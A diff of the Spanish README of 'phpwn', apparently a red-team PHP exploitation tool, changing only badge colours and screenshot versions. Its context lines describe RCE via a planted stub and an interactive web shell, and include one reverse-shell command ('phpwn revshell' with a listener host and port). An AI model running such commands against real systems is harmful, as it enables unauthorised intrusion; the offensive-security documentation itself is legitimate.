@@ -3,18 +3,18 @@
 
   *Leer antes de disparar. No exagerar. Dejar el objetivo como lo encontraste.*
 
-  ![Python](https://img.shields.io/badge/Python-3.9%2B-625e58?style=flat-square&logo=python&logoColor=f2efe7)
-  ![Dependencias](https://img.shields.io/badge/dependencias-ninguna-e0b13c?style=flat-square)
+  ![Python](https://img.shields.io/badge/Python-3.9%2B-3776AB?style=flat-square&logo=python&logoColor=white)
+  ![Dependencias](https://img.shields.io/badge/dependencias-ninguna-2ea043?style=flat-square)
   ![Enfoque](https://img.shields.io/badge/enfoque-red%20team-e84c40?style=flat-square)
-  ![Licencia](https://img.shields.io/badge/licencia-MIT-625e58?style=flat-square)
-  ![Tests](https://img.shields.io/badge/tests-68%20passing-e0b13c?style=flat-square)
+  ![Licencia](https://img.shields.io/badge/licencia-MIT-a371f7?style=flat-square)
+  ![Tests](https://img.shields.io/badge/tests-68%20passing-2ea043?style=flat-square)
   ![CI](https://github.com/notnomoro/phpwn/actions/workflows/ci.yml/badge.svg)
 
   ➡️ [Instalación](docs/instalacion.md) | [Comandos](docs/comandos.md) | [Laboratorio](lab/README.md) | [Reportar un problema](https://github.com/notnomoro/phpwn/issues) ⬅️
 
   <br>
 
-  <img src="docs/screenshots/exploit.gif?v=4" alt="phpwn exploit: RCE confirmado con stub plantado" width="780">
+  <img src="docs/screenshots/exploit.gif?v=5" alt="phpwn exploit: RCE confirmado con stub plantado" width="780">
 </div>
 
 ---
@@ -147,12 +147,12 @@ phpwn revshell https://objetivo/ --lhost 10.10.14.5 --lport 4444
 
 <div align="center">
 
-<img src="docs/screenshots/diagnose.gif?v=4" alt="diagnose: matriz de parámetros con un sink confirmado" width="720">
+<img src="docs/screenshots/diagnose.gif?v=5" alt="diagnose: matriz de parámetros con un sink confirmado" width="720">
 <br><sub><b>diagnose</b> · un parámetro lee ficheros, el resto se ignora</sub>
 
 <br><br>
 
-<img src="docs/screenshots/shell.gif?v=4" alt="shell interactiva: comandos, PHP puro, subir y bajar ficheros" width="720">
+<img src="docs/screenshots/shell.gif?v=5" alt="shell interactiva: comandos, PHP puro, subir y bajar ficheros" width="720">
 <br><sub><b>shell</b> · cada orden es una sola petición sobre el stub</sub>
 
 </div>
